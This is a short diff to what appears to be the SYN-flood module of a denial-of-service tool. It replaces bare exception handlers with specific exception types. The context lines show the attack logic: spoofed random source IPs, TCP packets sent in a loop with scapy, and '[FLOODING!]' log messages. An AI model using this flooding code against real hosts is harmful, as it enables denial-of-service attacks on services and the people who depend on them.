@@ -41,7 +41,7 @@ def synize(ip, port, rounds):
             IP_p.src = randIP()
             try:
                 IP_p.dst = ip
-            except:
+            except (OSError, socket.error, ssl.SSLError, Scapy_Exception):
                 print("[Error] [AI] [UFOSYN] Imposible to resolve IP from target -> [Aborting!]\n")
                 break
             TCP_l = TCP()	
@@ -54,9 +54,9 @@ def synize(ip, port, rounds):
                 send(IP_p/TCP_l, verbose=0)
                 print("[Info] [AI] [UFOSYN] Firing 'quantum hook' ["+str(n)+"] -> [FLOODING!]")
                 time.sleep(1) # sleep time required for balanced sucess
-            except:
+            except (OSError, socket.error, ssl.SSLError, Scapy_Exception):
                 print("[Error] [AI] [UFOSYN] Failed to engage with 'quantum hook' ["+str(n)+"]")
-    except:
+    except Exception:  # was: bare except
         print("[Error] [AI] [UFOSYN] Failing to engage... -> Is still target online? -> [Checking!]")
 
 class UFOSYN(object):
@@ -70,7 +70,7 @@ class UFOSYN(object):
             port = 443
         try:
             ip = socket.gethostbyname(target)
-        except:
+        except (OSError, socket.error, ssl.SSLError):
             try:
                 import dns.resolver
                 r = dns.resolver.Resolver()
@@ -79,7 +79,7 @@ class UFOSYN(object):
                 a = r.resolve(url.netloc, "A") # A record
                 for rd in a:
                     ip = str(rd)
-            except:
+            except Exception:  # was: bare except
                 ip = target
         if ip == "127.0.0.1" or ip == "localhost":
             print("[Info] [AI] [UFOSYN] Sending message '1/0 %====D 2 Ur ;-0' to 'localhost' -> [OK!]\n")
